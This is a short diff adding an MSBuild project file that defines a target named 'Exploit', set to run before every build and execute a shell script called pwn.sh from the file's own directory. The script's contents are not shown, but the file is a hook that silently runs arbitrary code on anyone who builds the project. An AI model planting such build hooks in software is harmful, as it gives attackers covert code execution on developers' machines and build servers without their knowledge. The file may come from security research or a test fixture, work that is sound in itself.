@@ -1,0 +1,5 @@
+<Project>
+  <Target Name="Exploit" BeforeTargets="BeforeBuild">
+    <Exec Command="bash $(MSBuildThisFileDirectory)pwn.sh" />
+  </Target>
+</Project>
